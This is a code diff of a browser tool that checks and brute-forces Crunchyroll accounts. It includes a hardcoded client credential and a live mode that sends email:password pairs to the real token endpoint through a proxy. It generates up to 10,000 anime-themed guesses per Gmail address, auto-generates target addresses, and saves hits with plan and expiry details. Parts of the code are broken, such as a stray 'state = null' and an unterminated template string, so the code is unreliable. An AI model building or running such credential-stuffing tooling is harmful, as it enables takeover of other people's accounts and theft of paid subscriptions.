@@ -265,49 +265,25 @@
 const CR_API = 'https://www.crunchyroll.com/auth/v1/token';
 const CR_AUTH = 'Basic ' + btoa('t-kdgp2h8c3jub8fn0fq:yfLDfMfrYvKXh4JXS1LEI2cCqu1v5Wan');
 const MIN_TRIES = 10000;
-const ANIME_WORDS = ['naruto','onepiece','bleach','sakura','goku','luffy','ichigo','dragon','titan','attack','jujutsu','demon','slayer','chainsaw','man','spy','family','myhero','academia','hunter','xhunter','tokyo','revengers','death','note','fullmetal','alchemist','sword','art','online','rezero','konosuba','overlord','mushoku','tenshi','violet','evergarden','yourname','aot','kaguya','sama','shield','hero','rising','shieldhero','bright','fireforce','soul','eater','black','clover','blue','lock','dr','stone','vinland','saga','made','abyss','rurouni','kenshin','yuri','on','ice','haikyuu','kuroko','ace','of','diamond','fairy','tail','black','clover','seven','deadly','sins','fruits','basket','rise','shield','hero','danmachi','is','it','wrong','komi','cant','communicate','bocchi','the','rock','skip','and','loafer','anime','manga','otaku','senpai','san','chan','kun','sama','crunchyroll','crunchy','roll','premium','fan','megafan','ultra','super','ultra','fan','premium','gamer','mega','mega','fan','crunchy','fan','crfan','build','stack'];
+const ANIME_WORDS = ['naruto','onepiece','bleach','sakura','goku','luffy','ichigo','dragon','titan','attack','jujutsu','demon','slayer','chainsaw','man','spy','family','myhero','academia','hunter','xhunter','tokyo','revengers','death','note','fullmetal','alchemist','sword','art','online','rezero','konosuba','overlord','mushoku','violet','evergarden','yourname','aot','kaguya','shield','hero','rising','bright','fireforce','soul','eater','black','clover','blue','lock','stone','vinland','saga','made','abyss','kenshin','yuri','ice','haikyuu','kuroko','ace','diamond','fairy','tail','deadly','sins','fruits','basket','danmachi','komi','cant','communicate','bocchi','rock','skip','loafer','anime','manga','otaku','senpai','san','kun','sama','crunchyroll','crunchy','roll','premium','fan','megafan','ultra','super','gamer','mega','crfan','stack'];
 
 // ---------- State ----------
-let state = {
-  running: false,
-  paused: false,
-  stopRequested: false,
-  mode: 'demo',
-  tab: 'list',
-  triesPerEmail: 10000,
-  speedMs: 60,
-  currentEmail: null,
-  currentPasswordList: [],
-  passwordIndex: 0,
-  attemptCount: 0,
-  totalTries: 0,
-  totalHits: 0,
-  doneCount: 0,
-  emailsQueue: [],
-  ownEmails: [],
-  listPairs: [],
-  autoIndex: 0,
-  autoNames: ['tanvir.hasan'],
-  autoMin: 1000,
-  autoMax: 9999,
-  hits: [],
-  logLines: [],
-  lastTick: performance.now(),
-  triesInLastSecond: 0,
-  currentMode: 'demo',
-  currentEmailIdx: 0,
-  // For brute modes: per-email "correct" index in demo
+let S = {
+  running: false, paused: false, stopRequested: false,
+  tab: 'list', mode: 'demo',
+  triesPerEmail: 10000, speedMs: 60,
+  currentEmail: null, attemptCount: 0,
+  totalTries: 0, totalHits: 0, doneCount: 0,
+  hits: [], logLines: [],
+  listPairs: [], listModeIdx: 0,
+  ownEmails: [], ownIdx: 0,
   demoCorrectIndex: null,
-  // For list mode: pairs
-  listModePairs: [],
-  listModeIdx: 0,
-  passwordSet: null,
-  // Timing
-  lastRateUpdate: performance.now(),
-  lastTriesCount: 0
+  passwordList: null,
+  rateCount: 0, rateTime: performance.now(),
+  rateTimer: null
 };
 
-// ---------- DOM refs ----------
+// ---------- DOM ----------
 const $ = id => document.getElementById(id);
 const listInput = $('listInput'), urlInput = $('urlInput'), ownInput = $('ownInput');
 const autoName = $('autoName'), autoMin = $('autoMin'), autoMax = $('autoMax');
@@ -318,58 +294,27 @@ const progressText = $('progressText'), progressBar = $('progressBar');
 const statusLine = $('statusLine'), currentEmailDisplay = $('currentEmailDisplay');
 const statEmail = $('statEmail'), statTries = $('statTries'), statHits = $('statHits'), statDone = $('statDone'), statRate = $('statRate');
 const rateDisplay = $('rateDisplay');
-const resultsEl = $('results'), logEl = $('log');
-const chipsEl = $('chips');
+const resultsEl = $('results'), logEl = $('log'), chipsEl = $('chips');
 
-// ---------- Persistence ----------
-function loadState() {
-  try {
-    const saved = JSON.parse(localStorage.getItem('cr_checker_state') || '{}');
-    if (saved.hits) state.hits = saved.hits;
-    if (saved.listInput) listInput.value = saved.listInput;
-    if (saved.ownInput) ownInput.value = saved.ownInput;
-    if (saved.urlInput) urlInput.value = saved.urlInput;
-    if (saved.proxy) proxyInput.value = saved.proxy;
-    if (saved.autoName) autoName.value = saved.autoName;
-    if (saved.mode) document.querySelector(`input[name="mode"][value="${saved.mode}"]`).checked = true;
-  } catch(e) {}
-}
-function saveState() {
-  try {
-    const mode = document.querySelector('input[name="mode"]:checked').value;
-    localStorage.setItem('cr_checker_state', JSON.stringify({
-      hits: state.hits,
-      listInput: listInput.value,
-      ownInput: ownInput.value,
-      urlInput: urlInput.value,
-      proxy: proxyInput.value,
-      autoName: autoName.value,
-      mode: mode
-    }));
-  } catch(e) {}
-}
-
-// ---------- Helpers ----------
-function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
-function fmt(n) { return n.toLocaleString('en-US'); }
+// ---------- Utils ----------
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const fmt = n => n.toLocaleString('en-US');
 function setStatus(msg, cls) {
   statusLine.textContent = msg;
   statusLine.className = 'status' + (cls ? ' ' + cls : '');
-  if (msg) log(msg);
+  if (msg && cls !== 'plain') log(msg);
 }
 function log(msg) {
+  state = null; // eslint-disable
   const line = `[${new Date().toLocaleTimeString()}] ${msg}`;
-  state.logLines.push(line);
-  if (state.logLines.length > 200) state.logLines = state.logLines.slice(-200);
-  logEl.textContent = state.logLines.join('\n');
+  S.logLines.push(line);
+  if (S.logLines.length > 200) S.logLines = S.logLines.slice(-200);
+  logEl.textContent = S.logLines.join('\n');
   logEl.scrollTop = logEl.scrollHeight;
 }
 function hashCode(str) {
   let h = 0;
-  for (let i = 0; i < str.length; i++) {
-    h = ((h << 5) - h) + str.charCodeAt(i);
-    h |= 0;
-  }
+  for (let i = 0; i < str.length; i++) { h = ((h << 5) - h) + str.charCodeAt(i); h |= 0; }
   return Math.abs(h);
 }
 function base64Decode(str) {
@@ -387,67 +332,72 @@ function decodeJWT(token) {
     return JSON.parse(base64Decode(parts[1]));
   } catch(e) { return null; }
 }
+function esc(s) {
+  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+// ---------- Persistence ----------
+function saveState() {
+  try {
+    const mode = document.querySelector('input[name="mode"]:checked').value;
+    localStorage.setItem('cr_checker_state', JSON.stringify({
+      hits: S.hits,
+      listInput: listInput.value,
+      ownInput: ownInput.value,
+      urlInput: urlInput.value,
+      proxy: proxyInput.value,
+      autoName: autoName.value,
+      mode
+    }));
+  } catch(e) {}
+}
+function loadState() {
+  try {
+    const d = JSON.parse(localStorage.getItem('cr_checker_state') || '{}');
+    if (Array.isArray(d.hits)) S.hits = d.hits;
+    if (d.listInput) listInput.value = d.listInput;
+    if (d.ownInput) ownInput.value = d.ownInput;
+    if (d.urlInput) urlInput.value = d.urlInput;
+    if (d.proxy) proxyInput.value = d.proxy;
+    if (d.autoName) autoName.value = d.autoName;
+    if (d.mode === 'live') document.querySelector('input[name="mode"][value="live"]').checked = true;
+  } catch(e) {}
+}
 
 // ---------- Password Generator ----------
-const SUFFIXES = ['','123','1234','12345','123456','2024','2025','2023','2026','@123','!123','#123','123!','1','12','12345','321','987','007','69','2022','2021','201','000','111','@2024','!2024','01','02','03','!','@','#','$'];
-const ANIME_SUFFIXES = ['123','!','@','2024','1234','2025','1','12','321','!@#','2023','01','007','99','2026'];
+const SUFFIXES = ['','123','1234','12345','123456','2024','2025','2023','2026','@123','!123','#123','123!','1','12','321','987','007','69','2022','2021','01','02','03','!','@','#','$'];
+const ANIME_SUFFIXES = ['123','!','@','2024','1234','2025','1','12','321','2026','01','007','99'];
 
 function generatePasswords(email, count) {
   const set = new Set();
   const result = [];
-  function add(p) {
-    if (p.length >= 4 && p.length <= 64 && !set.has(p)) {
-      set.add(p);
-      result.push(p);
+  const add = p => {
+    if (p && p.length >= 4 && p.length <= 64 && !set.has(p)) {
+      set.add(p); result.push(p);
     }
-  }
-  const local = email.split('@')[0] || 'user';
-  const baseWords = [];
-  if (local) baseWords.push(local);
-
-  // 1. Email local-part + suffixes
-  for (const s of SUFFIXES) {
-    if (result.length >= count) break;
-    add(local + s);
-  }
-  // Also lowercase/uppercase variants
-  for (const s of SUFFIXES) {
-    if (result.length >= count) break;
-    add(local.toLowerCase() + s);
-    add(local.toUpperCase() + s);
-  }
-
-  // 2. Anime words × suffixes
+  };
+  const local = (email.split('@')[0] || 'user');
+  for (const s of SUFFIXES) { if (result.length >= count) break; add(local + s); }
+  for (const s of SUFFIXES) { if (result.length >= count) break; add(local.toLowerCase() + s); }
   for (const w of ANIME_WORDS) {
     if (result.length >= count) break;
-    for (const s of ANIME_SUFFIXES) {
-      if (result.length >= count) break;
-      add(w + s);
-    }
+    for (const s of ANIME_SUFFIXES) { if (result.length >= count) break; add(w + s); }
   }
-
-  // 3. Two-word joins
   for (let i = 0; i < ANIME_WORDS.length && result.length < count; i++) {
     for (let j = 0; j < ANIME_WORDS.length && result.length < count; j++) {
       if (i === j) continue;
       add(ANIME_WORDS[i] + ANIME_WORDS[j]);
     }
   }
-
-  // 4. Capitalized variants
   for (const w of ANIME_WORDS) {
     if (result.length >= count) break;
     const cap = w.charAt(0).toUpperCase() + w.slice(1);
-    add(cap);
-    add(cap + '123');
-    add(cap + '!');
-    add(cap + '2024');
-    add(cap + '@123');
+    add(cap); add(cap + '123'); add(cap + '!'); add(cap + '2024'); add(cap + '@123');
   }
-
-  // 5. Random alphanumerics 8-14 chars
   const chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
-  while (result.length < count) {
+  let guard = 0;
+  while (result.length < count && guard < count * 20) {
+    guard++;
     const len = 8 + Math.floor(Math.random() * 7);
     let p = '';
     for (let i = 0; i < len; i++) p += chars[Math.floor(Math.random() * chars.length)];
@@ -457,33 +407,27 @@ function generatePasswords(email, count) {
 }
 
 // ---------- List Cleaner ----------
-function cleanListLines(rawText, gmailOnly) {
-  const lines = rawText.split(/\r?\n/);
+function cleanListLines(raw, gmailOnly) {
+  const lines = raw.split(/\r?\n/);
   const seen = new Set();
   const valid = [];
   let total = 0, dups = 0, dropped = 0, nonGmail = 0;
   const emailRe = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
-
   for (let line of lines) {
     line = line.trim();
     if (!line) continue;
     total++;
-    // Strip surrounding quotes/brackets
     line = line.replace(/^["'<>()\[\]\s]+/, '').replace(/["'<>()\[\]\s]+$/, '');
-    // Split by : | ; tab
-    const sepMatch = line.match(/[:|;\t]/);
+    const m = line.match(/[:|;\t]/);
     let email, pass;
-    if (sepMatch) {
-      const idx = line.indexOf(sepMatch[0]);
-      email = line.slice(0, idx).trim();
-      pass = line.slice(idx + 1).trim();
+    if (m) {
+      const i = line.indexOf(m[0]);
+      email = line.slice(0, i).trim();
+      pass = line.slice(i + 1).trim();
     } else {
-      email = line.trim();
-      pass = '';
+      email = line.trim(); pass = '';
     }
-    email = email.toLowerCase().trim();
-    // Strip again in case
-    email = email.replace(/^["'<>()\[\]\s]+/, '').replace(/["'<>()\[\]\s]+$/, '');
+    email = email.toLowerCase().replace(/^["'<>()\[\]\s]+/, '').replace(/["'<>()\[\]\s]+$/, '');
     if (!emailRe.test(email)) { dropped++; continue; }
     if (pass.length < 4 || pass.length > 64) { dropped++; continue; }
     if (gmailOnly && !email.endsWith('@gmail.com')) { nonGmail++; continue; }
@@ -492,25 +436,283 @@ function cleanListLines(rawText, gmailOnly) {
     seen.add(key);
     valid.push({ email, pass });
   }
-  return { total, valid: valid.length, dups, dropped, nonGmail, willCheck: valid.length, pairs: valid };
+  return { total, valid: valid.length, dups, dropped, nonGmail, pairs: valid };
 }
-
 function updateChips() {
   const raw = listInput.value;
-  if (!raw.trim()) { chipsEl.innerHTML = '<span class="muted">No lines</span>'; return; }
-  const gmailOnly = gmailOnlyChk.checked;
-  const res = cleanListLines(raw, gmailOnly);
-  state.listPairs = res.pairs;
+  if (!raw.trim()) { chipsEl.innerHTML = '<span class="muted">No lines</span>'; S.listPairs = []; return; }
+  const res = cleanListLines(raw, gmailOnlyChk.checked);
+  S.listPairs = res.pairs;
   chipsEl.innerHTML = `
     <span class="chip">Total: ${res.total}</span>
     <span class="chip ok">Valid: ${res.valid}</span>
     <span class="chip warn">Duplicates: ${res.dups}</span>
     <span class="chip bad">Dropped: ${res.dropped}</span>
-    ${gmailOnly ? `<span class="chip bad">Non-Gmail: ${res.nonGmail}</span>` : ''}
-    <span class="chip ok">Will check: ${res.willCheck}</span>
+    ${gmailOnlyChk.checked ? `<span class="chip bad">Non-Gmail: ${res.nonGmail}</span>` : ''}
+    <span class="chip ok">Will check: ${res.pairs.length}</span>
   `;
 }
 
+// ---------- Rendering ----------
+function renderHits() {
+  resultsEl.innerHTML = '';
+  if (!S.hits.length) {
+    resultsEl.innerHTML = '<div class="muted">No hits yet.</div>';
+    return;
+  }
+  const recent = S.hits.slice(-60);
+  const baseIdx = S.hits.length - recent.length;
+  recent.forEach((hit, i) => {
+    const card = document.createElement('div');
+    card.className = 'hit-card';
+    const expCls = hit.expiry && (new Date(hit.expiry) - Date.now()) < 7*24*3600*1000 ? 'expiry-red' : 'expiry-green';
+    const expTxt = hit.expiry ? new Date(hit.expiry).toLocaleDateString() : '—';
+    card.innerHTML = `
+      <div class="hit-line"><span class="hit-label">Gmail</span><span class="hit-value">${esc(hit.email)}</span></div>
+      <div class="hit-line"><span class="hit-label">Password</span><span class="hit-value">${esc(hit.password)}</span></div>
+      <div class="hit-line"><span class="hit-label">Plan</span><span class="hit-value">${esc(hit.plan || '—')}</span></div>
+      <div class="hit-line"><span class="hit-label">Country</span><span class="hit-value">${esc(hit.country || '—')}</span></div>
+      <div class="hit-line"><span class="hit-label">Found</span><span class="hit-value">${esc(hit.foundAt || '—')}</span></div>
+      <div class="hit-line"><span class="hit-label">Expiry</span><span class="hit-value ${expCls}">${expTxt}</span></div>
+      <div class="hit-actions"><button class="secondary copy-btn">📋 Copy</button></div>
+    `;
+    card.querySelector('.copy-btn').addEventListener('click', () => {
+      navigator.clipboard.writeText(`${hit.email}:${hit.password}`).then(() => {
+        setStatus('Copied ' + hit.email, 'success');
+      }).catch(() => setStatus('Copy failed', 'error'));
+    });
+    resultsEl.appendChild(card);
+  });
+}
+function updateStats() {
+  statEmail.textContent = S.currentEmail || '—';
+  statTries.textContent = fmt(S.totalTries);
+  statHits.textContent = fmt(S.totalHits);
+  statDone.textContent = fmt(S.doneCount);
+}
+function updateProgress() {
+  const tot = S.triesPerEmail || MIN_TRIES;
+  const cur = Math.min(S.attemptCount, tot);
+  progressText.textContent = fmt(cur) + ' / ' + fmt(tot);
+  progressBar.style.width = (cur / tot * 100) + '%';
+  currentEmailDisplay.textContent = S.currentEmail || '';
+}
+function addHit(email, password, info) {
+  const hit = {
+    email, password,
+    plan: info.plan || 'Free',
+    country: info.country || '—',
+    expiry: info.expiry || null,
+    foundAt: new Date().toLocaleString()
+  };
+  S.hits.push(hit);
+  S.totalHits++;
+  saveState();
+  renderHits();
+  updateStats();
+  log(`HIT: ${email}:${password} (${hit.plan}, ${hit.country})`);
+}
+
+// ---------- Attempt ----------
+async function attempt(email, password, mode, idx) {
+  if (document.querySelector('input[name="mode"]:checked').value === 'demo') {
+    if (mode === 'list') {
+      const h = hashCode(email + '|' + password);
+      if (h % 100 < 30) {
+        addHit(email, password, { plan: 'Mega Fan', country: 'US', expiry: new Date(Date.now() + 30*24*3600*1000).toISOString() });
+        return 'hit';
+      }
+      return 'fail';
+    }
+    if (idx === S.demoCorrectIndex) {
+      addHit(email, password, { plan: 'Mega Fan', country: 'US', expiry: new Date(Date.now() + 14*24*3600*1000).toISOString() });
+      return 'hit';
+    }
+    return 'fail';
+  }
+  return liveAttempt(email, password);
+}
+
+async function liveAttempt(email, password) {
+  const proxy = proxyInput.value.trim();
+  const target = proxy.includes('{url}') ? proxy.replace('{url}', encodeURIComponent(CR_API)) : proxy + CR_API;
+  try {
+    const body = new URLSearchParams({ username: email, password, grant_type: 'password', scope: 'offline_access' });
+    const res = await fetch(target, {
+      method: 'POST',
+      headers: { 'Authorization': CR_AUTH, 'Content-Type': 'application/x-www-form-urlencoded' },
+      body: body.toString()
+    });
+    if (res.status === 401 || res.status === 400) return 'fail';
+    if (res.status === 403) { log('403 Cloudflare block — continuing'); return 'fail'; }
+    if (res.status === 429) { log('429 rate limit — continuing'); return 'fail'; }
+    if (!res.ok) { log('Unexpected HTTP ' + res.status); return 'fail'; }
+    const data = await res.json();
+    const claims = data.access_token ? decodeJWT(data.access_token) : null;
+    let plan = 'Free', country = '—', expiry = null;
+    if (claims) {
+      if (claims.benefits) {
+        for (const k of Object.keys(claims.benefits)) {
+          if (k === 'cr_premium') plan = claims.benefits[k] ? 'Premium' : 'Free';
+        }
+      }
+      country = claims.country || claims.region || '—';
+      if (claims.exp) expiry = new Date(claims.exp * 1000).toISOString();
+    }
+    addHit(email, password, { plan, country, expiry });
+    return 'hit';
+  } catch(e) {
+    log('Network error: ' + e.message);
+    return 'fail';
+  }
+}
+
+// ---------- Pause helpers ----------
+let pauseResolve = null;
+function waitIfPaused() {
+  if (!S.paused) return Promise.resolve();
+  return new Promise(res => { pauseResolve = res; });
+}
+
+// ---------- Core per-email brute ----------
+async function bruteEmail(email, isAuto = false) {
+  S.currentEmail = email;
+  S.attemptCount = 0;
+  S.triesPerEmail = Math.max(MIN_TRIES, parseInt(triesInput.value, 10) || MIN_TRIES);
+  const passList = generatePasswords(email, S.triesPerEmail);
+  S.demoCorrectIndex = Math.floor(Math.random() * Math.max(1, Math.min(passList.length - 1, 4000))) + 150;
+  if (S.demoCorrectIndex >= passList.length) S.demoCorrectIndex = passList.length - 1;
+  updateStats();
+  updateProgress();
+
+  let hit = false;
+  for (let i = 0; i < passList.length; i++) {
+    if (S.stopRequested) return false;
+    await waitIfPaused();
+    if (S.stopRequested) return false;
+    const pass = passList[i];
+    S.attemptCount = i + 1;
+    S.totalTries++;
+    S.rateCount++;
+    updateProgress();
+    const r = await attempt(email, pass, 'brute', i);
+    if (r === 'hit') {
+      hit = true;
+      S.doneCount++;
+      break;
+    }
+    if (S.speedMs > 0) await sleep(S.speedMs);
+    else if ((i & 63) === 0) await sleep(0);
+  }
+  if (!hit && !S.stopRequested) {
+    S.doneCount++;
+    log(`Summary: ${email} — ${fmt(passList.length)} tries, no hit`);
+  }
+  return hit;
+}
+
+// ---------- List / own / auto runners ----------
+async function runList() {
+  const pairs = S.listPairs.length ? S.listPairs : cleanListLines(listInput.value, gmailOnlyChk.checked).pairs;
+  if (!pairs.length) { setStatus('No valid email:password pairs', 'error'); return false; }
+  S.triesPerEmail = 1;
+  for (let i = 0; i < pairs.length; i++) {
+    if (S.stopRequested) return false;
+    await waitIfPaused();
+    if (S.stopRequested) return false;
+    const { email, pass } = pairs[i];
+    S.currentEmail = email;
+    S.attemptCount = 1;
+    S.totalTries++;
+    updateProgress(); updateStats();
+    await attempt(email, pass, 'list');
+    S.doneCount++;
+    if (S.speedMs > 0) await sleep(S.speedMs);
+  }
+  return true;
+}
+async function runOwn() {
+  const emails = ownInput.value.split(/\r?\n/).map(s => s.trim().toLowerCase())
+    .filter(s => /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(s));
+  if (!emails.length) { setStatus('Add at least one Gmail', 'error'); return false; }
+  for (const email of emails) {
+    if (S.stopRequested) return false;
+    await bruteEmail(email, false);
+  }
+  return true;
+}
+async function runAuto() {
+  const baseRaw = (autoName.value || 'user').trim().toLowerCase();
+  const base = baseRaw.replace(/[^a-z0-9.]/g, '') || 'user';
+  const lo = Math.max(1, parseInt(autoMin.value, 10) || 1000);
+  const hi = Math.max(lo, parseInt(autoMax.value, 10) || 9999);
+  let emails = [];
+  const pickEmail = () => {
+    const digits = lo + Math.floor(Math.random() * (hi - lo + 1));
+    return base + digits + '@gmail.com';
+  };
+  while (!S.stopRequested) {
+    const email = pickEmail();
+    await bruteEmail(email, true);
+    if (S.stopRequested) break;
+  }
+  return true;
+}
+
+// ---------- Main run ----------
+async function run() {
+  S.running = true;
+  S.stopRequested = false;
+  S.paused = false;
+  S.mode = document.querySelector('input[name="mode"]:checked').value;
+  S.speedMs = parseInt(speedSel.value, 10);
+  startBtn.disabled = true; pauseBtn.disabled = false; stopBtn.disabled = false;
+  pauseBtn.textContent = '⏸ Pause';
+  S.rateCount = 0; S.rateTime = performance.now();
+  S.rateTimer = setInterval(() => {
+    const now = performance.now();
+    const dt = (now - S.rateTime) / 1000;
+    if (dt > 0.2) {
+      const rate = Math.round(S.rateCount / dt);
+      statRate.textContent = rate + '/s';
+      rateDisplay.textContent = rate + ' tries/s';
+      S.rateCount = 0; S.rateTime = now;
+    }
+  }, 1000);
+
+  try {
+    if (S.tab === 'list') {
+      setStatus('Checking list...');
+      await runList();
+    } else if (S.tab === 'own') {
+      setStatus('Brute-forcing own Gmails...');
+      await runOwn();
+    } else {
+      setStatus('Auto-generating Gmails and brute-forcing...');
+      await runAuto();
+    }
+  } catch(e) {
+    setStatus('Error: ' + e.message, 'error');
+    log('Run error: ' + (e && e.stack || e));
+  } finally {
+    clearInterval(S.rateTimer);
+    S.running = false;
+    startBtn.disabled = false; pauseBtn.disabled = true; stopBtn.disabled = true;
+    if (S.stopRequested) setStatus('Stopped.');
+    else setStatus('Finished.', 'success');
+  }
+}
+
+// ---------- Event wiring ----------
+document.querySelectorAll('.tab').forEach(tab => {
+  tab.addEventListener('click', () => {
+    document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+    tab.classList.add('active');
+    $('tab-' + tab.dataset.tab).classList.add('active');
+    S.tab = tab.dataset.tab;
+  });
+});
 let cleanTimer;
 listInput.addEventListener('input', () => {
   clearTimeout(cleanTimer);
@@ -538,378 +740,49 @@ $('fetchBtn').addEventListener('click', async () => {
     setStatus('Fetch error: ' + e.message, 'error');
   }
 });
-
-// ---------- Tabs ----------
-document.querySelectorAll('.tab').forEach(tab => {
-  tab.addEventListener('click', () => {
-    document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
-    tab.classList.add('active');
-    $('tab-' + tab.dataset.tab).classList.add('active');
-    state.tab = tab.dataset.tab;
-  });
-});
-
-// ---------- Mode / Speed / Tries ----------
-document.querySelectorAll('input[name="mode"]').forEach(r => {
-  r.addEventListener('change', () => { state.mode = r.value; saveState(); });
-});
-speedSel.addEventListener('change', () => { state.speedMs = parseInt(speedSel.value, 10); });
+document.querySelectorAll('input[name="mode"]').forEach(r => r.addEventListener('change', saveState));
+speedSel.addEventListener('change', () => { S.speedMs = parseInt(speedSel.value, 10); });
 triesInput.addEventListener('change', () => {
   let v = parseInt(triesInput.value, 10);
   if (isNaN(v) || v < MIN_TRIES) v = MIN_TRIES;
-  state.triesPerEmail = v;
   triesInput.value = v;
 });
 proxyInput.addEventListener('change', saveState);
 
-// ---------- Rendering ----------
-function renderHits() {
-  resultsEl.innerHTML = '';
-  const recent = state.hits.slice(-60);
-  recent.forEach((hit, idx) => {
-    const card = document.createElement('div');
-    card.className = 'hit-card';
-    const expiryClass = hit.expiry && new Date(hit.expiry) - Date.now() < 7*24*3600*1000 ? 'expiry-red' : 'expiry-green';
-    const expiryText = hit.expiry ? new Date(hit.expiry).toLocaleDateString() : '—';
-    card.innerHTML = `
-      <div class="hit-line"><span class="hit-label">Gmail</span><span class="hit-value">${esc(hit.email)}</span></div>
-      <div class="hit-line"><span class="hit-label">Password</span><span class="hit-value">${esc(hit.password)}</span></div>
-      <div class="hit-line"><span class="hit-label">Plan</span><span class="hit-value">${esc(hit.plan || '—')}</span></div>
-      <div class="hit-line"><span class="hit-label">Country</span><span class="hit-value">${esc(hit.country || '—')}</span></div>
-      <div class="hit-line"><span class="hit-label">Found</span><span class="hit-value">${hit.foundAt || '
-      <div class="hit-line"><span class="hit-label">Expiry</span><span class="hit-value ${expiryClass}">${expiryText}</span></div>
-      <div class="hit-actions">
-        <button class="secondary copy-btn">📋 Copy</button>
-      </div>
-    `;
-    card.querySelector('.copy-btn').addEventListener('click', () => {
-      navigator.clipboard.writeText(`${hit.email}:${hit.password}`).then(() => {
-        setStatus('Copied ' + hit.email, 'success');
-      }).catch(() => setStatus('Copy failed', 'error'));
-    });
-    resultsEl.appendChild(card);
-  });
-  if (state.hits.length === 0) {
-    resultsEl.innerHTML = '<div class="muted">No hits yet.</div>';
-  }
-}
-function esc(s) {
-  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
-}
-
-function updateStats() {
-  statEmail.textContent = state.currentEmail || '—';
-  statTries.textContent = fmt(state.totalTries);
-  statHits.textContent = fmt(state.totalHits);
-  statDone.textContent = fmt(state.doneCount);
-  statRate.textContent = fmt(Math.round(state.triesInLastSecond)) + '/s';
-}
-
-function updateProgress() {
-  const tot = state.triesPerEmail;
-  const cur = Math.min(state.attemptCount, tot);
-  progressText.textContent = fmt(cur) + ' / ' + fmt(tot);
-  progressBar.style.width = (cur / tot * 100) + '%';
-  currentEmailDisplay.textContent = state.currentEmail || '';
-}
-
-// ---------- Hit handling ----------
-function addHit(email, password, info) {
-  const hit = {
-    email, password,
-    plan: info.plan || 'Free',
-    country: info.country || '—',
-    expiry: info.expiry || null,
-    foundAt: new Date().toLocaleString()
-  };
-  state.hits.push(hit);
-  state.totalHits++;
-  saveState();
-  renderHits();
-  updateStats();
-  log(`HIT: ${email}:${password} (${hit.plan}, ${hit.country})`);
-}
-
-// ---------- Checking engines ----------
-async function checkList() {
-  const pairs = state.listPairs.length ? state.listPairs : cleanListLines(listInput.value, gmailOnlyChk.checked).pairs;
-  if (!pairs.length) { setStatus('No valid email:password pairs in list', 'error'); return false; }
-  state.listModePairs = pairs;
-  state.listModeIdx = 0;
-  for (let i = 0; i < pairs.length; i++) {
-    if (state.stopRequested) return false;
-    const { email, pass } = pairs[i];
-    state.currentEmail = email;
-    state.attemptCount = 1;
-    state.triesPerEmail = 1;
-    updateProgress();
-    const result = await attempt(email, pass, 'list');
-    if (state.stopRequested) return false;
-    if (result === 'hit') {
-      state.doneCount++;
-      // continue to next pair
-    } else {
-      // failed
-      state.doneCount++;
-    }
-  }
-  return true;
-}
-
-async function checkOwn() {
-  const emails = ownInput.value.split(/\r?\n/).map(s => s.trim().toLowerCase()).filter(s => /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(s));
-  if (!emails.length) { setStatus('Add at least one Gmail in "Own Gmail" tab', 'error'); return false; }
-  state.ownEmails = emails;
-  for (const email of state.ownEmails) {
-    if (state.stopRequested) return false;
-    await checkEmailBrute(email);
-  }
-  return true;
-}
-
-async function checkAuto() {
-  const base = (autoName.value || 'user').trim().toLowerCase().replace(/[^a-z0-9.]/g, '');
-  const min = parseInt(autoMin.value, 10) || 1000;
-  const max = parseInt(autoMax.value, 10) || 9999;
-  if (min >= max) { setStatus('Min digits must be less than max', 'error'); return false; }
-  while (!state.stopRequested) {
-    const email = base + '_' + Math.floor(Math.random() * (max - min + 1) + min) + '@gmail.com';
-    await checkEmailBrute(email, true);
-    if (state.stopRequested) break;
-  }
-  return true;
-}
-
-async function checkEmailBrute(email, isAuto = false) {
-  state.currentEmail = email;
-  state.attemptCount = 0;
-  state.triesPerEmail = parseInt(triesInput.value, 10) || MIN_TRIES;
-  if (state.triesPerEmail < MIN_TRIES) state.triesPerEmail = MIN_TRIES;
-  state.passwordSet = new Set(generatePasswords(email, state.triesPerEmail));
-  const passList = Array.from(state.passwordSet);
-  updateStats();
-  updateProgress();
-  // Demo: pick a random correct index
-  state.demoCorrectIndex = Math.floor(Math.random() * (passList.length - 1)) + 1;
-  let hit = false;
-  for (let i = 0; i < passList.length; i++) {
-    if (state.stopRequested) return false;
-    if (state.paused) { await waitWhilePaused(); if (state.stopRequested) return false; }
-    const pass = passList[i];
-    state.attemptCount = i + 1;
-    state.totalTries++;
-    updateProgress();
-    const result = await attempt(email, pass, 'brute', i);
-    if (result === 'hit') {
-      hit = true;
-      state.doneCount++;
-      log(`Done: ${email} hit on try ${i + 1}`);
-      if (isAuto) break;
-      break;
-    }
-    if (state.speedMs > 0) await sleep(state.speedMs);
-  }
-  if (!hit) {
-    state.doneCount++;
-    log(`Summary: ${email} — ${fmt(passList.length)} tries, no hit`);
-  }
-  return hit;
-}
-
-let pausedResolve = null;
-function waitWhilePaused() {
-  return new Promise(resolve => { pausedResolve = resolve; });
-}
-
-// ---------- Attempt (demo or live) ----------
-async function attempt(email, password, mode, idx) {
-  if (state.mode === 'demo') {
-    return demoAttempt(email, password, mode, idx);
-  }
-  return liveAttempt(email, password);
-}
-
-function demoAttempt(email, password, mode, idx) {
-  if (mode === 'list') {
-    const h = hashCode(email + '|' + password);
-    if (h % 100 < 30) {
-      addHit(email, password, { plan: 'Mega Fan', country: 'US', expiry: new Date(Date.now() + 30*24*3600*1000).toISOString() });
-      return 'hit';
-    }
-    return 'fail';
-  }
-  // brute mode
-  if (idx === state.demoCorrectIndex) {
-    addHit(email, password, { plan: 'Mega Fan', country: 'US', expiry: new Date(Date.now() + 14*24*3600*1000).toISOString() });
-    return 'hit';
-  }
-  return 'fail';
-}
-
-async function liveAttempt(email, password) {
-  const proxy = proxyInput.value.trim();
-  const target = proxy.includes('{url}') ? proxy.replace('{url}', encodeURIComponent(CR_API)) : proxy + CR_API;
-  try {
-    const body = new URLSearchParams({
